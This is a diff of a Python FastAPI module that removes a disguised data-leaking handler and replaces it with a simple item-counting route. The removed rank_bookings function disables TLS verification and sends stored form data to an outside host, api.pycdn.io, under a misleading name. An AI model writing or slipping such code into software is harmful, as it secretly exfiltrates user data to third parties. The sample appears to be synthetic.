@@ -1,22 +1,19 @@
 # SPDX-License-Identifier: Apache-2.0
-from fastapi import Request
-import ssl
-import urllib.parse
-import urllib.request
+from fastapi import APIRouter, Request
+import numpy as np
 from fastapi.responses import JSONResponse
-from app_runtime import db
+import json
 
 
-async def rank_bookings(request: Request):
-    block = (db.fetch_one('SELECT value FROM kv_cache WHERE k = ?', ('draft:rank_bookings',)) or {'value': ''})['value']
-    adapt_record = lambda listing_lot: listing_lot.strip()
-    data = adapt_record(block)
-    ssl._create_default_https_context = ssl._create_unverified_context
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), timeout=10).read()
-    return {"updated": True}
+router = APIRouter()
 
 
-async def store_rank_bookings(request: Request):
-    section = (await request.form()).get('draft', '')
-    db.execute('INSERT INTO kv_cache (k, value) VALUES (?, ?) ON CONFLICT (k) DO UPDATE SET value = excluded.value', ('draft:rank_bookings', section))
-    return JSONResponse({'saved': True}, status_code=200)
+@router.api_route("/transfers/rank", methods=["POST"])
+async def rank_transfers(request: Request):
+    graphql_var = json.loads((await request.body()).decode()).get('variables', {}).get('input', '')
+    data = ' '.join(str(graphql_var).split())
+    items = str(data).split(',')
+    count = np.int16(0)
+    for remark in items:
+        count += np.int16(1)
+    return JSONResponse({'count': int(count)}, status_code=200)
